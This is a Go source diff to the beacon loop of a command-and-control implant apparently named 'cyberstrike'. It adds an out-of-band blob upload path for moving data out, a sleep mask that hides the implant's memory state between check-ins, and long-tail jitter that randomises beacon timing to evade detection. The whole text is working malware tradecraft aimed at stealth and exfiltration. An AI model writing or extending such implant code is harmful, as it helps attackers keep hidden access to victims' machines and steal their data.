@@ -20,6 +20,7 @@ import (
 
 	pb "github.com/cyberstrike/cyberstrike/gen/go/cyberstrike/v1"
 	"github.com/cyberstrike/cyberstrike/internal/harden"
+	"github.com/cyberstrike/cyberstrike/internal/hbpolicy"
 	"github.com/cyberstrike/cyberstrike/internal/provision"
 	"github.com/cyberstrike/cyberstrike/internal/wire"
 )
@@ -159,6 +160,7 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 
 		outFrames := pivots.DrainOutbound(32, 256<<10)
 		outFrames = append(outFrames, l3Relays.DrainOutbound(32, 256<<10)...)
+		blobOut.UploadOOB(ctx, c.http)
 		blobControls, blobFrames := blobOut.Collect()
 		controls := pendingControls
 		if len(blobControls) > 0 {
@@ -202,6 +204,10 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 					logger.Warn("bad control frame", "err", err)
 					continue
 				}
+				if ack := cm.GetBlobInitAck(); ack != nil && ack.GetOobEndpoint() != "" {
+					logger.Info("blob oob handoff offered", "transfer_id", ack.GetTransferId(),
+						"chunks", ack.GetOobChunkCount(), "chunk_size", ack.GetOobChunkSize())
+				}
 				blobOut.HandleControl(&cm)
 				if upd := cm.GetUpdateEndpoints(); upd != nil {
 					c.SetEndpoints(upd.GetEndpoints())
@@ -214,7 +220,7 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 						logger.Warn("heartbeat policy rejected", "err", err)
 					} else {
 						logger.Info("heartbeat policy applied", "sleep_sec", c.sleepSec, "jitter_pct", c.jitterPct,
-							"work_window", c.workWindow)
+							"work_window", c.workWindow, "long_tail_pct", c.longTailPct)
 					}
 					continue
 				}
@@ -294,8 +300,23 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 			if !sleepCtxOrWake(ctx, rt.Wake(), 500*time.Millisecond) {
 				return nil
 			}
-		} else if !profileSleep(ctx, rt.Wake(), nextIdleSleep(time.Now(), jitteredSleep(c), c.window)) {
-			return nil
+		} else {
+			sleepDur := nextIdleSleep(time.Now(), jitteredSleep(c), c.window)
+			guard, maskErr := sealSleepState(c, ring)
+			if maskErr != nil {
+				logger.Warn("sleep mask seal failed", "err", maskErr)
+			}
+			slept := profileSleep(ctx, rt.Wake(), sleepDur)
+			if guard != nil {
+				if restoreErr := guard.Restore(c, ring); restoreErr != nil {
+					logger.Error("sleep mask restore failed", "err", restoreErr)
+					c.resetTransport()
+				}
+				guard.Destroy()
+			}
+			if !slept {
+				return nil
+			}
 		}
 	}
 }
@@ -360,13 +381,16 @@ func jitteredSleep(c *implantClient) time.Duration {
 		base = 200 * time.Millisecond
 	}
 	jitter := time.Duration(c.jitterPct) * base / 100
-	if jitter <= 0 {
-		return base
+	d := base
+	if jitter > 0 {
+		delta := time.Duration(rand.Int63n(int64(2*jitter)+1)) - jitter
+		d = base + delta
+		if d < 100*time.Millisecond {
+			d = 100 * time.Millisecond
+		}
 	}
-	delta := time.Duration(rand.Int63n(int64(2*jitter)+1)) - jitter
-	d := base + delta
-	if d < 100*time.Millisecond {
-		d = 100 * time.Millisecond
+	if c.longTailPct > 0 {
+		d = hbpolicy.LongTailDelay(d, c.longTailPct, rand.Float64())
 	}
 	return d
 }
